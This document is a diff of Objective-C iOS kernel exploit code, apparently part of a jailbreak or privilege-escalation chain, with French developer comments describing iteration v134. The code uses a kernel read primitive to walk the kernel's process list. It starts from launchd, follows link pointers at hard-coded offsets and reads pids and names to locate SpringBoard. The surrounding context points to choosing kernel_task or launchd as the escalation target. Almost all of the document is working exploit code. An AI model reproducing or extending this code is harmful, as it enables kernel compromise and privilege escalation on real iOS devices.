@@ -1660,19 +1660,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v133: B1b -- MESURE PURE: marcher la liste des processus, en entier.
+    // v134: B1b -- MESURE PURE: SpringBoard, en remontant depuis launchd.
     //
-    // v132 a etabli deux choses :
-    //   - la marche depuis notre proc FONCTIONNE (23 processus, ops=48), donc
-    //     l'ANE tient bien plus que les ~40 operations que je craignais ;
-    //   - les pid sont tous >= 580 (836 -> 580 en descendant) : mon filtre
-    //     « pid 2..64 » pour chercher SpringBoard etait faux sur cet appareil.
-    //     SpringBoard est plus bas dans la liste.
-    // La marche s'arretait aussi sur un echec de lecture isole (sPid=-4) alors
-    // que le maillon suivant etait lisible : on continue desormais.
+    // v133 a mesure la limite reelle de l'ANE : ~49 operations par run (v132
+    // s'arretait a 48, v133 a 49).  Marcher 200 processus depuis notre proc
+    // est donc hors de portee, et les pid sont tous >= 907 sur ce demarrage :
+    // SpringBoard est loin dans la liste.
     //
-    // Cout : 2 lectures par processus (maillon + pid), plus 2 pour le nom des
-    // pid < 256.  Budget 900, progression journalisee.  Aucune ecriture noyau.
+    // Autre sens, bien moins couteux : notre code de chaine resout deja le
+    // pid 1 -> le proc de launchd.  En remontant depuis launchd par le maillon
+    // PRECEDENT (proc+0x8), on va vers les pid croissants, et SpringBoard,
+    // lance tot, est tout pres de launchd.
+    //
+    // Aucune ecriture noyau.  Chaque maillon est decode (39 bits) et verifie
+    // canonique avant d'etre dereference.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1682,7 +1683,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 900;
+    const int B1B_BUDGET = 46;
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
 
@@ -1695,81 +1696,82 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v133 proc=%#llx selfpid=%d", p, getpid()]];
+            @"B1b_SYNC v134 proc=%#llx selfpid=%d", p, getpid()]];
 
-        uint64_t cur = p;
+        // ===== S1: le proc de launchd (pid 1), par notre chaine =====
+        uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
+        BOOL ok1 = [self chainResolveFull:1 c:&lc t:&lt p:&lp
+                                    thread:&lthread tro:&ltro
+                                credential:&lcred];
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S1_LAUNCHD ok=%d c=%#llx t=%#llx p=%#llx ops=%d",
+            ok1 ? 1 : 0, lc, lt, lp, b1bOps]];
+        if (!ok1 || ![self chainLooksLikeKernelPointer:lp]) {
+            [self writeRunLog:@"S1 ABORT proc de launchd introuvable"];
+            goto b1b_done;
+        }
+
+        // ===== S2: remonter vers les pid croissants par le maillon precedent =====
+        uint64_t cur = lp;
         int walked = 0;
-        int named = 0;
         int springboardPid = -1;
-        int minPid = 0x7fffffff;
-        for (int step = 0; step < 600 && b1bOps < B1B_BUDGET - 8; step++) {
-            uint64_t rawNext = 0;
-            int sNext = krw_kreadbuf(cur + 0x00, &rawNext, sizeof(rawNext));
-            b1bOps++;
-            if (sNext != KRWStatusOK) {
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S_WALK step=%d cur=%#llx sNext=%d -> arret", step, cur, sNext]];
-                break;
-            }
+        for (int step = 0; step < 12 && b1bOps < B1B_BUDGET - 5; step++) {
             uint32_t pid = 0;
             int sPid = krw_kreadbuf(cur + 0x60, &pid, sizeof(pid));
             b1bOps++;
-            if (sPid == KRWStatusOK) {
-                if ((int)pid < minPid) minPid = (int)pid;
-                if (walked < 60 || (walked % 25) == 0) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S_WALK step=%d proc=%#llx pid=%u next=%#llx ops=%d",
-                        step, cur, pid, rawNext, b1bOps]];
-                }
-                walked++;
-                if (pid >= 1 && pid < 256) {
-                    char nm[24];
-                    memset(nm, 0, sizeof(nm));
-                    int sName = krw_kreadbuf(cur + 0x56d, nm, sizeof(nm) - 1);
-                    b1bOps += 2;
-                    if (sName == KRWStatusOK) {
-                        named++;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S_NAME pid=%u name=\"%s\" proc=%#llx", pid, nm, cur]];
-                        if (strstr(nm, "SpringBoard") != NULL) {
-                            springboardPid = (int)pid;
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S_SPRINGBOARD pid=%d proc=%#llx ops=%d",
-                                springboardPid, cur, b1bOps]];
-                            break;
-                        }
-                    }
-                }
-            } else {
+            if (sPid != KRWStatusOK) {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S_WALK step=%d proc=%#llx sPid=%d (lecture ignoree) ops=%d",
-                    step, cur, sPid, b1bOps]];
+                    @"S2 step=%d proc=%#llx sPid=%d -> arret", step, cur, sPid]];
+                break;
+            }
+            char nm[24];
+            memset(nm, 0, sizeof(nm));
+            int sName = krw_kreadbuf(cur + 0x56d, nm, sizeof(nm) - 1);
+            b1bOps += 2;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S2_PROC step=%d proc=%#llx pid=%u name=\"%s\" sName=%d ops=%d",
+                step, cur, pid, (sName == KRWStatusOK) ? nm : "?", sName, b1bOps]];
+            walked++;
+            if (sName == KRWStatusOK && strstr(nm, "SpringBoard") != NULL) {
+                springboardPid = (int)pid;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S2_SPRINGBOARD pid=%d proc=%#llx ops=%d",
+                    springboardPid, cur, b1bOps]];
+                break;
             }
 
-            uint64_t nxt = dec39(rawNext);
-            if (![self chainLooksLikeKernelPointer:nxt]) {
+            uint64_t rawPrev = 0;
+            int sPrev = krw_kreadbuf(cur + 0x08, &rawPrev, sizeof(rawPrev));
+            b1bOps++;
+            if (sPrev != KRWStatusOK) {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S_WALK step=%d maillon non canonique raw=%#llx dec=%#llx -> arret",
-                    step, rawNext, nxt]];
+                    @"S2 step=%d sPrev=%d -> arret", step, sPrev]];
                 break;
             }
-            if (nxt == cur || nxt == p) {
+            uint64_t prev = dec39(rawPrev);
+            if (![self chainLooksLikeKernelPointer:prev]) {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S_WALK step=%d boucle sur %#llx -> arret", step, nxt]];
+                    @"S2 step=%d maillon non canonique raw=%#llx dec=%#llx -> arret",
+                    step, rawPrev, prev]];
                 break;
             }
-            cur = nxt;
+            if (prev == cur || prev == p) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S2 step=%d boucle sur %#llx -> arret", step, prev]];
+                break;
+            }
+            cur = prev;
         }
         [self writeRunLog:[NSString stringWithFormat:
-            @"S_RESULT walked=%d named=%d minPid=%d springboard=%d ops=%d budget=%d",
-            walked, named, minPid, springboardPid, b1bOps, B1B_BUDGET]];
+            @"S2_RESULT walked=%d springboard=%d ops=%d budget=%d",
+            walked, springboardPid, b1bOps, B1B_BUDGET]];
 
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v133: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v134: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
